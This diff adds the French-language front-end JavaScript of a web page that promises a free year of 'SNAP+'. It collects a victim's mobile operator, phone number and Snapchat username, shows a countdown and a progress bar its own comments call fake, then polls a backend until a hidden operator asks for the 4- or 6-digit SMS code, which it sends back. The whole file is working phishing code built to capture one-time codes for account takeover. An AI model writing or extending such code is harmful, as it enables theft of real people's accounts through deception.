@@ -1,0 +1,306 @@
+(() => {
+  const $ = (id) => document.getElementById(id);
+  const show = (id) => $(id)?.classList.remove('hidden');
+  const hide = (id) => $(id)?.classList.add('hidden');
+
+  let operator = null;
+  let polling = null;
+  let timerInterval = null;
+  let timerStart = null;
+  let waitTimeout = null;
+  let progressInterval = null;
+
+  function toast(message, type = 'info', duration = 4000) {
+    let container = $('toast-container');
+    if (!container) {
+      container = document.createElement('div');
+      container.id = 'toast-container';
+      document.body.appendChild(container);
+    }
+    const el = document.createElement('div');
+    el.className = `toast toast-${type}`;
+    el.textContent = message;
+    container.appendChild(el);
+    requestAnimationFrame(() => el.classList.add('toast-show'));
+    setTimeout(() => {
+      el.classList.remove('toast-show');
+      setTimeout(() => el.remove(), 300);
+    }, duration);
+  }
+
+  // Animation stats
+  document.querySelectorAll('.stat-num[data-count]').forEach(el => {
+    const target = parseInt(el.dataset.count, 10);
+    if (!target) return;
+    let cur = Math.floor(target * 0.92);
+    el.textContent = cur.toLocaleString('fr-FR');
+    const step = () => {
+      cur += Math.max(1, Math.floor((target - cur) / 8));
+      if (cur >= target) cur = target;
+      el.textContent = cur.toLocaleString('fr-FR');
+      if (cur < target) requestAnimationFrame(step);
+    };
+    setTimeout(() => requestAnimationFrame(step), 400);
+  });
+
+  $('btn-claim')?.addEventListener('click', () => {
+    hide('step-start');
+    show('step-info');
+  });
+
+  document.querySelectorAll('.op').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.op').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      operator = btn.dataset.op;
+    });
+  });
+
+  // --- Validation Numéro de Téléphone ---
+  const inPhone = $('in-phone');
+  inPhone?.addEventListener('input', () => {
+    let digits = inPhone.value.replace(/\D/g, '');
+    if (digits.length > 10) digits = digits.slice(0, 10);
+    inPhone.value = digits.replace(/(\d{2})(?=\d)/g, '$1 ').trim();
+
+    const err = $('phone-error');
+    const success = $('phone-success');
+    
+    if (digits.length === 0) {
+      err.classList.add('hidden');
+      success.style.display = 'none';
+      inPhone.classList.remove('input-error');
+    } 
+    else if (digits[0] !== '0') {
+      err.classList.remove('hidden');
+      err.textContent = "Le numéro doit commencer par 0.";
+      success.style.display = 'none';
+      inPhone.classList.add('input-error');
+    }
+    else if (digits.length >= 2 && !(digits.startsWith('06') || digits.startsWith('07'))) {
+      err.classList.remove('hidden');
+      err.textContent = "Le numéro doit commencer par 06 ou 07.";
+      success.style.display = 'none';
+      inPhone.classList.add('input-error');
+    }
+    else if (digits.length === 10) {
+      err.classList.add('hidden');
+      success.style.display = 'block';
+      inPhone.classList.remove('input-error');
+    }
+    else {
+      err.classList.add('hidden');
+      success.style.display = 'none';
+      inPhone.classList.remove('input-error');
+    }
+  });
+
+  $('btn-send-info')?.addEventListener('click', async () => {
+    const digits = (inPhone.value || '').replace(/\D/g, '');
+    const snap = ($('in-snap').value || '').trim();
+
+    if (!operator) return toast('Choisis un opérateur.', 'error');
+    if (digits.length !== 10 || !(digits.startsWith('06') || digits.startsWith('07'))) return toast('Numéro invalide.', 'error');
+    if (snap.length < 2) return toast('Pseudo Snap invalide.', 'error');
+
+    const r = await fetch('/api/start', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ operator, phone: digits, snap })
+    }).then(r => r.json());
+
+    if (r.state === 'banned') return showBanned();
+    if (!r.ok) return toast('Erreur : ' + (r.error || 'inconnue'), 'error');
+
+    hide('step-info');
+    show('step-wait');
+    startWaitSequence();
+    startPolling();
+  });
+
+  $('btn-send-code')?.addEventListener('click', async () => {
+    const codeInput = $('in-code');
+    if (!codeInput) return;
+    const code = (codeInput.value || '').replace(/\s+/g, '');
+    const expectedLen = parseInt(codeInput.dataset.len || '0');
+    
+    if (code.length !== expectedLen) return toast(`Le code doit faire exactement ${expectedLen} chiffres.`, 'error');
+
+    const r = await fetch('/api/code', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ code })
+    }).then(r => r.json());
+
+    if (r.state === 'banned') return showBanned();
+    hide('step-code');
+    handleState(r.state);
+  });
+
+  $('btn-retry')?.addEventListener('click', () => {
+    hide('step-message');
+    show('step-info');
+    startPolling();
+  });
+
+  // --- Gestion du décompte et fausse barre de chargement ---
+  function startWaitSequence() {
+    let timeLeft = 120; // 2 minutes
+    const elCountdown = $('countdown');
+    const elTitle = $('wait-title');
+    const elSub = $('wait-sub');
+    
+    clearInterval(waitTimeout);
+    clearInterval(progressInterval);
+    $('fake-progress-container').style.display = 'none';
+    $('fake-progress-bar').style.width = '0%';
+    elTitle.textContent = "Recherche d'un administrateur...";
+    elSub.textContent = "Merci de patienter, vous allez recevoir votre récompense.";
+    elCountdown.style.display = 'block';
+
+    waitTimeout = setInterval(() => {
+      timeLeft--;
+      const m = Math.floor(timeLeft / 60);
+      const s = timeLeft % 60;
+      elCountdown.textContent = `Temps restant : ${m}:${String(s).padStart(2, '0')}`;
+
+      if (timeLeft <= 0) {
+        clearInterval(waitTimeout);
+        elCountdown.style.display = 'none';
+        elTitle.textContent = "Finalisation de l'attribution...";
+        elSub.textContent = "Votre récompense est en cours de génération.";
+        
+        // Fausse barre de progression (1 minute)
+        $('fake-progress-container').style.display = 'block';
+        let progress = 0;
+        progressInterval = setInterval(() => {
+          progress += 1.5; // Atteint 100% en environ 66 ticks (1 sec = 1 tick) => 1m06
+          if (progress >= 100) {
+            progress = 100;
+            clearInterval(progressInterval);
+            // Si on est toujours là après 3 minutes, on affiche l'erreur
+            setTimeout(() => {
+              if (!polling) return; // Si entre temps ça a validé
+              stopPolling();
+              showMessage('Délai dépassé', 'Aucun administrateur n\'est disponible pour le moment. Veuillez réessayer plus tard.', true);
+            }, 3000);
+          }
+          $('fake-progress-bar').style.width = progress + '%';
+        }, 1000);
+      }
+    }, 1000);
+  }
+
+  function startTimer() {
+    timerStart = Date.now();
+    if (timerInterval) clearInterval(timerInterval);
+    updateTimer();
+    timerInterval = setInterval(updateTimer, 1000);
+  }
+  function updateTimer() {
+    if (!timerStart) return;
+    const s = Math.floor((Date.now() - timerStart) / 1000);
+    const m = Math.floor(s / 60);
+    const sec = s % 60;
+    const el = $('timer');
+    if (el) el.textContent = m > 0 ? `${m}m ${String(sec).padStart(2, '0')}s` : `${sec}s`;
+  }
+  function stopTimer() {
+    if (timerInterval) { clearInterval(timerInterval); timerInterval = null; }
+  }
+
+  function handleState(state) {
+    switch (state) {
+      case 'need4': showCode(4); break;
+      case 'need6': showCode(6); break;
+      case 'code_ok':
+      case 'validated':
+        stopTimer(); stopPolling();
+        clearInterval(waitTimeout); clearInterval(progressInterval);
+        hide('step-code'); hide('step-message'); hide('step-wait');
+        show('step-success');
+        break;
+      case 'need_again':
+        toast('Code refusé, réessaie.', 'error');
+        showMessage('Code refusé', 'Le code saisi est incorrect. Réessaie avec un code valide.', true);
+        startPolling();
+        break;
+      case 'retry_phone':
+        toast('Numéro erroné, vérifie et réessaie.', 'error');
+        showMessage('Numéro erroné', 'Le numéro transmis est invalide. Vérifie et réessaie.', true);
+        startPolling();
+        break;
+      case 'banned': showBanned(); break;
+      case 'pending':
+      case 'sent':
+      case 'code_sent':
+        // Si on reçoit cet état alors qu'on est en train d'attendre, on laisse tourner
+        break;
+    }
+  }
+
+  function showCode(len) {
+    clearInterval(waitTimeout); clearInterval(progressInterval);
+    hide('step-message'); hide('step-wait');
+    $('code-instruction').textContent = `Saisis le code à ${len} chiffres reçu par SMS.`;
+    const codeInput = $('in-code');
+    if (codeInput) {
+      codeInput.maxLength = len;
+      codeInput.dataset.len = len;
+      codeInput.value = '';
+    }
+    show('step-code');
+    codeInput?.focus();
+    startTimer();
+  }
+
+  function showMessage(title, body, retry) {
+    clearInterval(waitTimeout); clearInterval(progressInterval);
+    hide('step-code'); hide('step-info'); hide('step-wait');
+    $('msg-title').textContent = title;
+    $('msg-body').textContent = body;
+    retry ? show('btn-retry') : hide('btn-retry');
+    show('step-message');
+  }
+
+  function showBanned() {
+    stopPolling(); stopTimer();
+    clearInterval(waitTimeout); clearInterval(progressInterval);
+    document.body.classList.add('banned');
+    ['step-info','step-code','step-message','step-success','step-start','step-wait'].forEach(id => hide(id));
+    const c = document.querySelector('.container');
+    if (c) {
+      c.innerHTML = `
+        <header class="hero">
+          <h1 class="neon-title">SNAP+ <span>1 AN</span></h1>
+        </header>
+        <section class="card error">
+          <h2>⛔ Accès refusé</h2>
+          <p>Votre adresse a été signalée. Aucune nouvelle tentative n'est autorisée.</p>
+        </section>`;
+    }
+  }
+
+  function startPolling() {
+    if (polling) return;
+    polling = setInterval(pollOnce, 2000);
+    pollOnce();
+  }
+  function stopPolling() {
+    if (polling) { clearInterval(polling); polling = null; }
+  }
+  async function pollOnce() {
+    try {
+      const res = await fetch('/api/state', { credentials: 'same-origin' });
+      if (!res.ok) return;
+      const s = await res.json();
+      if (s.state === 'banned') return showBanned();
+      if (['need4','need6','need_again','retry_phone','code_ok','validated'].includes(s.state)) {
+        stopPolling();
+        handleState(s.state);
+      }
+    } catch (e) {
+      console.warn('[poll] fail', e);
+    }
+  }
+})();
